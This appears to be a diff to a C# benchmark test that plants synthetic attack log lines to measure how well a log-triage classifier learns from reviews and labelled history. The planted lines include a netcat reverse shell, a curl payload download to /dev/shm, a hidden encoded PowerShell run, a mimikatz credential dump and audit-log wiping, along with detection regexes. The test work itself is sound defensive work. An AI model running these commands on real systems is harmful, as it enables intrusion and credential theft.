@@ -4,6 +4,7 @@ using System.Globalization;
 using System.Text;
 using System.Text.Json.Nodes;
 using Llm.Api.Chat.Tools;
+using Llm.Api.Pipelines;
 using Llm.Core.Data;
 using Llm.Core.Pipelines;
 using Microsoft.AspNetCore.Mvc.Testing;
@@ -34,22 +35,31 @@ public sealed class PipelineBenchmarkTests(AppFixture app, ITestOutputHelper out
     private static readonly DateTimeOffset Start = new(2026, 3, 1, 0, 0, 0, TimeSpan.Zero);
     private static readonly string[] Users = ["ann", "bob", "carol", "dave", "erin", "frank", "grace", "heidi", "ivan", "judy", "deploy", "backup"];
 
-    private sealed record Line(string Text, bool Bad);
+    private sealed record Line(string Text, bool Bad, bool Novel = false);
 
-    /// <summary>One event a second, so an event's time says which line it was.</summary>
-    private static List<Line> Generate(int count, Func<Random, DateTimeOffset, string> routine, Func<Random, DateTimeOffset, string>[] attacks)
+    /// <summary>One event a second, so an event's time says which line it was. One in every <paramref name="every"/> is planted;
+    /// with <paramref name="novel"/>, every fifth of those is a kind of attack no rule or review has seen.</summary>
+    private static List<Line> Generate(int count, Func<Random, DateTimeOffset, string> routine, Func<Random, DateTimeOffset, string>[] attacks,
+        int seed, int offset, int every, Func<Random, DateTimeOffset, string>? novel)
     {
-        var random = new Random(20261220);
-        return [.. Enumerable.Range(0, count).Select(i => i % 200 == 137
-            ? new Line(attacks[i / 200 % attacks.Length](random, Start.AddSeconds(i)), true)
-            : new Line(routine(random, Start.AddSeconds(i)), false))];
+        var random = new Random(seed);
+        return [.. Enumerable.Range(0, count).Select(i =>
+        {
+            var at = Start.AddSeconds(offset + i);
+            if (i % every != every / 2)
+            {
+                return new Line(routine(random, at), false);
+            }
+            var nth = i / every;
+            return novel is not null && nth % 5 == 4 ? new Line(novel(random, at), true, true) : new Line(attacks[nth % attacks.Length](random, at), true);
+        })];
     }
 
     private static string Pick(Random r, params string[] from) => from[r.Next(from.Length)];
 
     private static string User(Random r) => Users[r.Next(Users.Length)];
 
-    private static (string Name, string Type, string Header, string[] Rules, List<Line> Lines)[] Logs(int count)
+    private static (string Name, string Type, string Header, string[] Rules, List<Line> Lines)[] Logs(int count, int seed = 20261220, int offset = 0, int every = 200, bool withNovel = false)
     {
         static string Audit(Random r, DateTimeOffset at, string type, string rest) => $"type={type} msg=audit({at.ToUnixTimeSeconds()}.{r.Next(1000):000}:{r.Next(1, 999999)}): pid={r.Next(100, 60000)} uid=0 {rest}";
         static string Sys(DateTimeOffset at, Random r, string rest) => $"{at.ToString("MMM d HH:mm:ss", CultureInfo.InvariantCulture)} web{r.Next(1, 9)} {rest}";
@@ -71,7 +81,7 @@ public sealed class PipelineBenchmarkTests(AppFixture app, ITestOutputHelper out
                     (r, at) => Audit(r, at, "EXECVE", $"a0=\"usermod\" a1=\"-G sudo {User(r)}\""),
                     (r, at) => Audit(r, at, "EXECVE", "a0=\"nc\" a1=\"-e /bin/sh 203.0.113.9 4444\""),
                     (r, at) => Audit(r, at, "EXECVE", "a0=\"auditctl\" a1=\"-D\""),
-                ])),
+                ], seed, offset, every, withNovel ? (r, at) => Audit(r, at, "EXECVE", "a0=\"curl\" a1=\"-s\" a2=\"http://203.0.113.9/x.sh\" a3=\"-o\" a4=\"/dev/shm/x\"") : null)),
             ("sshd", "text/plain", "", ["Accepted .* for root", "Failed password for invalid user", "session opened for user root by \\(uid=[1-9]", "authorized_keys"], Generate(count,
                 (r, at) => r.Next(3) switch
                 {
@@ -84,7 +94,7 @@ public sealed class PipelineBenchmarkTests(AppFixture app, ITestOutputHelper out
                     (r, at) => Sys(at, r, $"sshd[{r.Next(100, 9999)}]: Failed password for invalid user admin from 198.51.100.{r.Next(1, 250)} port 52011 ssh2"),
                     (r, at) => Sys(at, r, "sudo: session opened for user root by (uid=1001)"),
                     (r, at) => Sys(at, r, $"sudo: {User(r)} : COMMAND=/usr/bin/tee -a /root/.ssh/authorized_keys"),
-                ])),
+                ], seed, offset, every, withNovel ? (r, at) => Sys(at, r, $"sudo: {User(r)} : COMMAND=/usr/bin/chmod 4755 /tmp/.sh") : null)),
             ("windows security", "text/plain", "", ["audit log was cleared", "-enc(odedcommand)? ", "added to the Administrators", "mimikatz|sekurlsa"], Generate(count,
                 (r, at) => r.Next(3) switch
                 {
@@ -97,7 +107,7 @@ public sealed class PipelineBenchmarkTests(AppFixture app, ITestOutputHelper out
                     (r, at) => Win(at, r, 4688, User(r), "A new process has been created: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AA=="),
                     (r, at) => Win(at, r, 4732, User(r), "A member was added to the Administrators group: svc_update"),
                     (r, at) => Win(at, r, 4688, User(r), "A new process has been created: C:\\Temp\\m.exe sekurlsa::logonpasswords"),
-                ])),
+                ], seed, offset, every, withNovel ? (r, at) => Win(at, r, 4698, User(r), "A scheduled task was created: Updater running C:\\Users\\Public\\a.bat at every logon") : null)),
             ("forensic timeline", "text/csv", "time,host,user,message\n", ["vssadmin delete shadows", @"\\Temp\\.*\.(exe|ps1) created", "Run key .* added", "timestomp"], Generate(count,
                 (r, at) => Fs(at, r, User(r), r.Next(3) switch
                 {
@@ -110,7 +120,7 @@ public sealed class PipelineBenchmarkTests(AppFixture app, ITestOutputHelper out
                     (r, at) => Fs(at, r, User(r), $"File C:\\Windows\\Temp\\svc{r.Next(99)}.exe created"),
                     (r, at) => Fs(at, r, User(r), "Registry Run key HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\updater added"),
                     (r, at) => Fs(at, r, User(r), "File C:\\Windows\\System32\\evil.dll timestomp: created time set before the disk was formatted"),
-                ])),
+                ], seed, offset, every, withNovel ? (r, at) => Fs(at, r, User(r), "Browser uploaded secrets.7z to a public file-sharing site") : null)),
         ];
     }
 
@@ -199,6 +209,147 @@ public sealed class PipelineBenchmarkTests(AppFixture app, ITestOutputHelper out
         foreach (var w in JsonNode.Parse(stats)!["workflows"]!.AsArray())
         {
             output.WriteLine("triage " + w!.ToJsonString());
+        }
+    }
+
+    private sealed record Score(int Attacks, int Flagged, int Seen, int Novel, int NovelSeen, int Routine, int FalseFlags, int Unsure)
+    {
+        public override string ToString() =>
+            $"attacks flagged {Flagged}/{Attacks}, flagged or unsure {Seen}/{Attacks}; new kind flagged or unsure {NovelSeen}/{Novel}; "
+            + $"false flags {FalseFlags}/{Routine}; unsure {Unsure}";
+    }
+
+    private static async Task<Score> ScoreAsync(WebApplicationFactory<Program> f, Guid id, List<Line> lines, int offset)
+    {
+        await using var scope = f.Services.CreateAsyncScope();
+        var db = scope.ServiceProvider.GetRequiredService<AppDbContext>();
+        var from = Start.AddSeconds(offset);
+        var to = from.AddSeconds(lines.Count);
+        var kept = (await db.PipelineEvents.AsNoTracking().Where(e => e.PipelineId == id && e.At >= from && e.At < to).Select(e => new { e.At, e.Status }).ToListAsync())
+            .Select(e => (Line: lines[(int)Math.Round((e.At - from).TotalSeconds)], e.Status)).ToList();
+        var known = lines.Count(l => l.Bad && !l.Novel);
+        bool Kept(string status) => status is PipelineEvent.Flagged or PipelineEvent.Unsure;
+        return new Score(known,
+            kept.Count(e => e.Line.Bad && !e.Line.Novel && e.Status == PipelineEvent.Flagged),
+            kept.Count(e => e.Line.Bad && !e.Line.Novel && Kept(e.Status)),
+            lines.Count(l => l.Novel), kept.Count(e => e.Line.Novel && Kept(e.Status)),
+            lines.Count(l => !l.Bad), kept.Count(e => !e.Line.Bad && e.Status == PipelineEvent.Flagged),
+            kept.Count(e => e.Status == PipelineEvent.Unsure));
+    }
+
+    private const int Test = 2000, History = 10000;
+
+    [PipelineBenchFact]
+    public async Task Teaching_laya_from_reviews()
+    {
+        var url = Environment.GetEnvironmentVariable("LAYA_URL")!;
+        using var f = app.Create(app.ConnectionStringFor("pipeteach_" + Guid.NewGuid().ToString("N")[..8]), new FakeGateway(),
+            new Dictionary<string, string?> { ["Auth:DataKey"] = "a-data-key-for-pipeline-bench", ["Modules:laya"] = "true", ["Laya:Url"] = url });
+        var admin = await new TestBrowser(f).SignedInAsync("admin", AppFixture.AdminPassword);
+        var laya = f.Services.GetRequiredService<LayaClient>();
+        var spec = new
+        {
+            questions = new { suspicious = new { type = "noul", instructions = "Is this log line a sign of an intrusion, an attacker or tampering with evidence?" } },
+            flagWhen = new { suspicious = new[] { "yes" } },
+        };
+        var history = Logs(History);
+        var only = Environment.GetEnvironmentVariable("PIPELINE_BENCH_LOG") ?? "";
+
+        for (var log = 0; log < history.Length; log++)
+        {
+            var (name, type, header, _, past) = history[log];
+            if (!name.StartsWith(only, StringComparison.Ordinal))
+            {
+                continue;
+            }
+            var batch = 0;
+
+            // Unseen events each time: another seed, later times.
+            async Task<string> TryAsync(Guid id)
+            {
+                batch++;
+                var offset = 100_000 * batch;
+                var fresh = Logs(Test, 7000 + batch, offset, 20, true)[log].Lines;
+                await FeedAsync(admin, id, header + string.Join('\n', fresh.Select(l => l.Text)) + "\n", type);
+                return (await ScoreAsync(f, id, fresh, offset)).ToString();
+            }
+
+            async Task<Guid> MakeAsync(string arm)
+            {
+                var id = (await admin.JsonAsync(await admin.PostAsync("/api/admin/pipelines", new { name = $"{name} {arm}", spec }))).GetProperty("id").GetGuid();
+                await FeedAsync(admin, id, header + string.Join('\n', past.Select(l => l.Text)) + "\n", type);
+                return id;
+            }
+
+            async Task StatsAsync(Guid id)
+            {
+                var (_, stats) = await laya.ForwardAsync(HttpMethod.Get, "/v1/triage/stats", null, CancellationToken.None);
+                var w = JsonNode.Parse(stats)!["workflows"]!.AsArray().Single(x => x!["name"]!.ToString() == $"pipeline-{id:N}")!;
+                output.WriteLine($"    classifier: ready {w["fast_ready"]}, taught {w["fast_taught"]!["suspicious"]}, paused {w["fast_paused"]}, answered {w["answered"]!["fast"]}");
+            }
+
+            // Arm 1: a person answers what the pipeline kept, newest first, as its page lists them.
+            output.WriteLine($"== {name}: reviews in the app");
+            var reviewed = await MakeAsync("reviews");
+            output.WriteLine($"  0 reviews: {await TryAsync(reviewed)}");
+            var done = 0;
+            var before = long.MaxValue;
+            var attacksSeen = 0;
+            var queue = new Queue<(long Id, bool Bad)>();
+            foreach (var level in new[] { 20, 100, 300, 1000 })
+            {
+                while (done < level)
+                {
+                    if (queue.Count == 0)
+                    {
+                        var page = await admin.JsonAsync(await admin.GetAsync($"/api/admin/pipelines/{reviewed}/events?before={before}"));
+                        foreach (var e in page.EnumerateArray())
+                        {
+                            before = e.GetProperty("id").GetInt64();
+                            var second = (int)Math.Round((e.GetProperty("at").GetDateTimeOffset() - Start).TotalSeconds);
+                            // Only the history: a person does not know the test's answers.
+                            if (second < History)
+                            {
+                                queue.Enqueue((before, past[second].Bad));
+                            }
+                        }
+                        if (page.GetArrayLength() == 0)
+                        {
+                            break;
+                        }
+                        continue;
+                    }
+                    var (eventId, bad) = queue.Dequeue();
+                    var answered = await admin.JsonAsync(await admin.PostAsync($"/api/admin/pipelines/{reviewed}/events/{eventId}/review", new { flag = bad, answers = new { suspicious = bad } }));
+                    Assert.True(answered.GetProperty("warning").ValueKind == System.Text.Json.JsonValueKind.Null, answered.ToString());
+                    attacksSeen += bad ? 1 : 0;
+                    done++;
+                }
+                output.WriteLine($"  {done} reviews ({attacksSeen} of them attacks): {await TryAsync(reviewed)}");
+                await StatsAsync(reviewed);
+            }
+
+            // Arm 2: labelled history given straight to the decision model (POST /v1/triage/feedback; no page does it).
+            output.WriteLine($"== {name}: labelled history through the API");
+            var taught = await MakeAsync("history");
+            var labelled = past.Select(l => (Message: type == "text/csv" ? l.Text.Split(",\"", 2)[1].TrimEnd('"') : LogReader.Read(l.Text)!.Message, l.Bad)).ToList();
+            var given = 0;
+            foreach (var level in new[] { 1000, History })
+            {
+                foreach (var part in labelled[given..level].Chunk(1000))
+                {
+                    var feedback = new JsonObject
+                    {
+                        ["workflow"] = $"pipeline-{taught:N}",
+                        ["items"] = new JsonArray([.. part.Select(l => (JsonNode)new JsonObject { ["state"] = l.Message, ["answers"] = new JsonObject { ["suspicious"] = l.Bad } })]),
+                    };
+                    var (status, body) = await laya.ForwardAsync(HttpMethod.Post, "/v1/triage/feedback", System.Text.Json.JsonSerializer.SerializeToUtf8Bytes(feedback), CancellationToken.None);
+                    Assert.True(status == 200, Encoding.UTF8.GetString(body));
+                }
+                given = level;
+                output.WriteLine($"  {level} labelled lines ({past.Take(level).Count(l => l.Bad)} attacks): {await TryAsync(taught)}");
+                await StatsAsync(taught);
+            }
         }
     }
 }
